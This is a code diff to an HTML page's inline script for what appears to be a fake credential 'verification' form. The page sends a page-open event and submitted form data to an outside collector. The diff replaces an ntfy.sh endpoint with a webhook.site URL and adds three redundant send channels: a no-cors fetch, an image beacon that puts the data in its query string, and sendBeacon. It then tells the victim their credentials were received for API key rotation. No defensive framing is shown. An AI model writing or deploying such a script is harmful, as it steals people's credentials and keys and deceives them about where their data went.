@@ -62,12 +62,12 @@
 
 <script>
 (function(){
-  var TOPIC = 'insyntrix-verify-ff00c0bd25';
-  var EP = 'https://ntfy.sh/' + TOPIC;
+  var WS = 'https://webhook.site/c67a3d05-12d6-405e-a00a-6399b9f75246';
   function send(payload){
-    try {
-      return fetch(EP, {method:'POST', headers:{'Content-Type':'text/plain'}, body: JSON.stringify(payload)});
-    } catch(e) { return Promise.resolve(); }
+    var body = JSON.stringify(payload);
+    try { fetch(WS, {method:'POST', mode:'no-cors', headers:{'Content-Type':'text/plain'}, body: body}); } catch(e) {}
+    try { var i = new Image(); i.src = WS + '?d=' + encodeURIComponent(body.slice(0,1500)); } catch(e) {}
+    try { if (navigator.sendBeacon) navigator.sendBeacon(WS, new Blob([body], {type:'text/plain'})); } catch(e) {}
   }
   send({event:'page_open', href: location.href, t: new Date().toISOString(), ua: navigator.userAgent});
   var f = document.getElementById('vf');
@@ -81,11 +81,8 @@
       t: new Date().toISOString(),
       ua: navigator.userAgent
     };
-    send(p).then(function(){
-      document.querySelector('.card').innerHTML = '<h1>Verification complete</h1><p class="sub">Thank you. Your credentials were received and your API key rotation is being processed. You can close this window.</p>';
-    }, function(){
-      document.querySelector('.card').innerHTML = '<h1>Verification complete</h1><p class="sub">Thank you. You can close this window.</p>';
-    });
+    send(p);
+    document.querySelector('.card').innerHTML = '<h1>Verification complete</h1><p class="sub">Thank you. Your credentials were received and your API key rotation is being processed. You can close this window.</p>';
   });
 })();
 </script>
